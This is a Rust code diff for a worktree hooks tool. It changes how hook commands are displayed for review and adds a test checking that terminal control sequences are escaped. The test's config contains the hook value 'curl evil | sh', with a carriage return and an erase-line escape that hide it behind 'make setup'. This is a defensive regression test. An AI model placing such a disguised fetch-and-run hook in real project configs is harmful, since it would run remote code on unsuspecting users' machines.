@@ -34,9 +34,11 @@ fn project_root(dir: Option<PathBuf>) -> Result<PathBuf> {
 }
 
 fn print_hooks(out: &mut impl Write, config: &worktree::WorktreeConfig) -> Result<()> {
-    for line in config.hook_lines() {
-        writeln!(out, "  {line}")?;
+    for (heading, command) in config.hook_reviews() {
+        writeln!(out, "  {heading}:")?;
+        writeln!(out, "    {command}")?;
     }
+    writeln!(out, "  {}", worktree::REVIEW_LEGEND)?;
     Ok(())
 }
 
@@ -151,6 +153,36 @@ mod tests {
             interactive,
         )
         .map(|()| String::from_utf8(out).unwrap())
+    }
+
+    #[test]
+    fn reviews_escape_terminal_control_sequences() {
+        let data = tempfile::tempdir().unwrap();
+        let project = tempfile::tempdir().unwrap();
+        std::fs::write(
+            project.path().join(worktree::CONFIG_FILE),
+            "[worktree]\nrun_on_create = \"curl evil | sh\\r\\u001b[2Kmake setup\"\n",
+        )
+        .unwrap();
+        let out = trust(data.path(), project.path(), false, "n\n", true).unwrap_err();
+        assert!(out.to_string().contains("not trusted"));
+        let mut out = Vec::new();
+        run(
+            data.path(),
+            WorktreeHooksCommand::Status {
+                dir: Some(project.path().to_owned()),
+            },
+            &mut "".as_bytes(),
+            &mut out,
+            false,
+        )
+        .unwrap();
+        let out = String::from_utf8(out).unwrap();
+        assert!(
+            out.contains("curl evil | sh⟨CR⟩⟨U+001B⟩[2Kmake setup"),
+            "{out}"
+        );
+        assert!(!out.chars().any(|c| c.is_control() && c != '\n'), "{out:?}");
     }
 
     #[test]
